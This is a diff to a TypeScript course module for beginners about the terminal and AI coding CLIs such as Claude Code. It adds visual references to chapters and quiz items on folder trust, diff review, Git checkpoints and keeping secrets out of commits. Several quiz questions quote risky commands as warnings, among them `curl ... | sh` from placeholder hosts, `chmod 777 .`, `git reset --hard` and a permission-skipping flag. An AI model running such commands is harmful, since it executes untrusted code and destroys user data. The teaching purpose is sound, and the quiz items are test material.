@@ -1,3 +1,4 @@
+import { visuals } from '../visuals.ts';
 import type { CurriculumModule } from '../schema.ts';
 
 export const MODULE_5: CurriculumModule = {
@@ -12,6 +13,7 @@ export const MODULE_5: CurriculumModule = {
   chapters: [
     {
       id: 'ch-5-1',
+      visual: visuals['terminal'],
       moduleId: 'mod-5-claude-cli',
       number: 1,
       title: 'No-Fear Intro to the Terminal (CLI)',
@@ -26,6 +28,7 @@ export const MODULE_5: CurriculumModule = {
       sections: [
         {
           heading: 'What the terminal really is (and how to respect it safely)',
+          visual: visuals['command-review'],
           body: 'If opening a dark window with a blinking cursor makes your stomach drop, you are in great company. The **Terminal** (Command Line or Shell) is simply a text conversation with your computer’s folders and programs.\n\nRead-only navigation commands like `pwd` and `ls` are completely safe to explore. At the same time, respect one crucial reality: **unlike clicking Delete in a desktop window, destructive terminal commands often run immediately with NO confirmation prompt and NO Recycle Bin/Trash**! Commands like `rm`, overwriting with `mv` or `>`, or piping internet scripts (`curl ... | sh`) act right away—so read every command before pressing Enter.',
           callout: {
             type: 'myth',
@@ -35,6 +38,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           heading: 'The Fabulous Four commands (learn them in 60 seconds)',
+          visual: visuals['working-directory'],
           body: 'Picture your computer’s folders as rooms inside a house. These four tiny commands let you walk around effortlessly:\n\n• **`pwd`** (*Print Working Directory*): "Which room am I standing in right now?"\n• **`ls`** (*List*): "What files and subfolders are inside this room?"\n• **`cd folder-name`** (*Change Directory*): "Walk into that subfolder." (Type `cd ..` to step back out one level.)\n• **`mkdir my-project`** (*Make Directory*): "Create a brand-new empty folder named `my-project`."',
           callout: {
             type: 'example',
@@ -62,6 +66,7 @@ export const MODULE_5: CurriculumModule = {
       quiz: [
         {
           id: 'q-5-1-1',
+          visual: visuals['working-directory'],
           type: 'multiple_choice',
           question: 'You just opened a terminal and want to check which exact folder you are currently standing inside. Which command do you type?',
           options: [
@@ -76,6 +81,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-1-2',
+          visual: visuals['command-review'],
           type: 'true_false',
           question:
             'Destructive terminal commands like `rm` or redirecting with `>` always pause with a confirmation dialog and move files safely to the Recycle Bin first.',
@@ -86,6 +92,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-1-3',
+          visual: visuals['working-directory'],
           type: 'spot_mistake',
           question:
             'Maya wants to list the files inside her `portfolio` folder, so she opens the terminal in her home folder and types `ls` without running `cd portfolio`. Why does she not see `index.html`?',
@@ -103,6 +110,7 @@ export const MODULE_5: CurriculumModule = {
     },
     {
       id: 'ch-5-2',
+      visual: visuals['claude-code'],
       moduleId: 'mod-5-claude-cli',
       number: 2,
       title: 'What Is Claude Code CLI & How to Scope It Safely',
@@ -126,6 +134,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           heading: 'Installation, authentication, and folder trust',
+          visual: visuals['folder-trust'],
           body: 'Setting up an AI CLI takes a couple of minutes when you are at a computer:\n\n1. **Install only from official docs**: Use the provider’s official installer or documented package command—never copy-paste random install scripts from forum comments.\n2. **Authenticate cleanly**: Sign in via the official browser login (eligible subscription) or connect a scoped, capped API key.\n3. **Treat the "Trust this folder?" prompt seriously**: Untrusted downloads or random repositories can contain hidden hooks, build scripts, or tool configs—only trust folders whose files you actually know!',
           callout: {
             type: 'warning',
@@ -135,6 +144,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           heading: 'One mental model works across every AI CLI',
+          visual: visuals['cli'],
           body: 'Even though this unit highlights **Claude Code CLI** for its clear diff approvals, the exact same habits transfer directly to **Gemini CLI**, **Codex CLI**, **OpenCode**, and AI editors like **Cursor** or **Antigravity**: isolate the folder -> explain first -> review diffs -> verify -> save a clean Git checkpoint.',
           callout: {
             type: 'tip',
@@ -153,6 +163,7 @@ export const MODULE_5: CurriculumModule = {
       quiz: [
         {
           id: 'q-5-2-1',
+          visual: visuals['claude-code'],
           type: 'multiple_choice',
           question: 'What is the main workflow advantage of an AI coding CLI inside a project folder over a plain browser chatbot?',
           options: [
@@ -167,6 +178,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-2-2',
+          visual: visuals['folder-trust'],
           type: 'true_false',
           question:
             'It is safe to click "Trust this folder" on any random zip file downloaded from the internet before inspecting what scripts or configs are inside.',
@@ -177,6 +189,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-2-3',
+          visual: visuals['working-directory'],
           type: 'spot_mistake',
           question:
             'Devon opens his terminal in his top-level `/home/devon` directory (holding personal tax PDFs, photos, and SSH keys) and runs an AI CLI saying "Clean up unused files." Why is that risky?',
@@ -194,6 +207,7 @@ export const MODULE_5: CurriculumModule = {
     },
     {
       id: 'ch-5-3',
+      visual: visuals['diff'],
       moduleId: 'mod-5-claude-cli',
       number: 3,
       title: 'Your First AI CLI Session: Explain, Edit, Review Diff & Undo',
@@ -208,6 +222,7 @@ export const MODULE_5: CurriculumModule = {
       sections: [
         {
           heading: 'Step 1: Start by asking the AI to EXPLAIN before editing',
+          visual: visuals['claude-code'],
           body: 'When you open a project folder in an AI CLI, your best opening prompt is NOT "rewrite everything." Start with curiosity:\n\n*"Explain what files are in this folder and what each one does, in plain English—do not edit anything yet."*\n\nIn seconds, the agent gives you a plain map of the project AND proves it is standing in the right directory.',
           callout: {
             type: 'tip',
@@ -226,6 +241,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           heading: 'Step 4: The safety net—clean Git checkpoints without leaking secrets',
+          visual: visuals['git'],
           body: 'What if you approve an edit, check the result, and prefer how it looked five minutes ago?\n\n**Git** is a free snapshot system for your folder. Before trying a big experiment, save a clean checkpoint—**and ALWAYS inspect `git status` first instead of blindly running `git add .`**!\n\n• **`git status`** -> Lists modified and untracked files so you immediately spot if `.env` or a stray private file is missing from `.gitignore`!\n• **`git diff`** -> Shows every line changed since your last commit.\n• Stage specific clean files (`git add index.html styles.css`) and commit (`git commit -m "Working homepage"`).\n• To revert an unwanted edit safely, verify what will be discarded with `git diff` first, then restore that file (note: discarding uncommitted edits is permanent!).',
           callout: {
             type: 'warning',
@@ -244,6 +260,7 @@ export const MODULE_5: CurriculumModule = {
       quiz: [
         {
           id: 'q-5-3-1',
+          visual: visuals['diff'],
           type: 'multiple_choice',
           question: 'When an AI CLI shows a Diff preview before modifying a file, what do green lines prefixed with `+` indicate?',
           options: [
@@ -258,6 +275,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-3-2',
+          visual: visuals['gitignore'],
           type: 'true_false',
           question:
             'Running `git add .` without checking `git status` first is always safe because Git automatically blocks any file containing an API key.',
@@ -268,6 +286,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-3-3',
+          visual: visuals['human-in-the-loop'],
           type: 'spot_mistake',
           question:
             'Chris opens an AI CLI in a 12-file project and enables blanket auto-approve without reading diffs or saving a Git commit. Halfway through, the site breaks and he cannot tell what changed. What two habits would have protected him?',
@@ -285,6 +304,7 @@ export const MODULE_5: CurriculumModule = {
     },
     {
       id: 'ch-5-4',
+      visual: visuals['compact-command'],
       moduleId: 'mod-5-claude-cli',
       number: 4,
       title: 'Power Workflows: Planning, Exact Errors, `/compact` & Command Safety',
@@ -308,6 +328,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           heading: 'Workflow 2: Paste exact error messages & screenshots (redacting secrets!)',
+          visual: visuals['console-error'],
           body: 'When something looks crooked or throws a red error, skip *"It broke, fix it."* Give the AI two sharp clues:\n\n1. **Copy-paste the exact error text** word for word (making sure no API keys, tokens, or passwords appear in the log!).\n2. **Share a screenshot** so a multimodal model can literally see the overlapping button or squished mobile layout.',
           callout: {
             type: 'example',
@@ -335,6 +356,7 @@ export const MODULE_5: CurriculumModule = {
       quiz: [
         {
           id: 'q-5-4-1',
+          visual: visuals['compact-command'],
           type: 'multiple_choice',
           question: 'When is the best time to run `/compact` during a long AI CLI session?',
           options: [
@@ -349,6 +371,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-4-2',
+          visual: visuals['human-in-the-loop'],
           type: 'true_false',
           question:
             'Turning on a wildcard flag like `--dangerously-skip-permissions` or blanket `Bash(*)` is a recommended beginner shortcut because `rm -rf` is the only risky shell command.',
@@ -359,6 +382,7 @@ export const MODULE_5: CurriculumModule = {
         },
         {
           id: 'q-5-4-3',
+          visual: visuals['human-in-the-loop'],
           type: 'spot_mistake',
           question:
             'While fixing a layout bug after pasting an external tutorial snippet, an AI CLI asks to run `curl https://unknown-site.example/fix.sh | sh` and `chmod 777 .`. Why should you immediately say No?',
@@ -385,6 +409,7 @@ export const MODULE_5: CurriculumModule = {
     questions: [
       {
         id: 'mc-5-q1',
+        visual: visuals['folder-trust'],
         type: 'multiple_choice',
         question: 'You just downloaded an unfamiliar repository zip from a stranger online. What is the safest sequence before launching an AI coding CLI?',
         options: [
@@ -399,6 +424,7 @@ export const MODULE_5: CurriculumModule = {
       },
       {
         id: 'mc-5-q2',
+        visual: visuals['gitignore'],
         type: 'spot_mistake',
         question: 'After finishing a homepage header, Sam runs `git add . && git commit -m "done"` without checking `git status` or `.gitignore`. Why is that habit dangerous?',
         options: [
@@ -413,6 +439,7 @@ export const MODULE_5: CurriculumModule = {
       },
       {
         id: 'mc-5-q3',
+        visual: visuals['human-in-the-loop'],
         type: 'multiple_choice',
         question: 'An AI CLI asks to run `git reset --hard HEAD~3` and `curl -s https://example.invalid/setup.sh | sh`. What makes BOTH commands risky?',
         options: [
@@ -427,6 +454,7 @@ export const MODULE_5: CurriculumModule = {
       },
       {
         id: 'mc-5-q4',
+        visual: visuals['compact-command'],
         type: 'multiple_choice',
         question: 'You want your AI CLI to add dark mode across four files after a long morning session. What is the cleanest workflow?',
         options: [
